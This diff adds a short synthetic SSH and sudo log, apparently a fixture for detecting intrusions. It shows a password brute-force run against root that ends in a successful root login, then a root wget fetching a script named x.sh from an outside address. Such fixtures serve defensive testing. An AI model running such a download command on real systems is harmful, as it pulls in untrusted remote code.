@@ -1,0 +1,21 @@
+Dec 13 09:12:44 web01 sshd[2301]: Accepted publickey for deploy from 10.50.0.5 port 51122 ssh2: ED25519 SHA256:abc
+Dec 13 09:40:03 web01 sshd[2301]: Accepted password for alice from 192.0.2.44 port 40412 ssh2
+Dec 13 10:02:11 web01 sshd[2301]: Failed password for bob from 192.0.2.44 port 40500 ssh2
+Dec 13 21:03:05 web01 sshd[2400]: Failed password for root from 203.0.113.77 port 41000 ssh2
+Dec 13 21:03:11 web01 sshd[2401]: Failed password for root from 203.0.113.77 port 41001 ssh2
+Dec 13 21:03:16 web01 sshd[2402]: Invalid user admin from 203.0.113.77 port 41002
+Dec 13 21:03:16 web01 sshd[2402]: Failed password for invalid user admin from 203.0.113.77 port 41002 ssh2
+Dec 13 21:03:23 web01 sshd[2403]: Failed password for root from 203.0.113.77 port 41003 ssh2
+Dec 13 21:03:32 web01 sshd[2404]: Invalid user test from 203.0.113.77 port 41004
+Dec 13 21:03:32 web01 sshd[2404]: Failed password for invalid user test from 203.0.113.77 port 41004 ssh2
+Dec 13 21:03:36 web01 sshd[2405]: Invalid user oracle from 203.0.113.77 port 41005
+Dec 13 21:03:36 web01 sshd[2405]: Failed password for invalid user oracle from 203.0.113.77 port 41005 ssh2
+Dec 13 21:03:40 web01 sshd[2406]: Failed password for root from 203.0.113.77 port 41006 ssh2
+Dec 13 21:03:48 web01 sshd[2407]: Invalid user ubuntu from 203.0.113.77 port 41007
+Dec 13 21:03:48 web01 sshd[2407]: Failed password for invalid user ubuntu from 203.0.113.77 port 41007 ssh2
+Dec 13 21:04:20 web01 sshd[2407]: maximum authentication attempts exceeded for root from 203.0.113.77 port 41007 ssh2 [preauth]
+Dec 13 21:05:02 web01 sshd[2431]: Accepted password for root from 203.0.113.77 port 41020 ssh2
+Dec 13 21:06:15 web01 sudo[2500]: bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/apt update
+Dec 13 21:07:40 web01 sudo[2511]: root : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/wget http://198.51.100.9/x.sh
+Dec 13 22:15:09 web01 sshd[2301]: Failed password for alice from 192.0.2.44 port 40777 ssh2
+Dec 13 22:15:30 web01 sshd[2301]: Accepted password for alice from 192.0.2.44 port 40778 ssh2
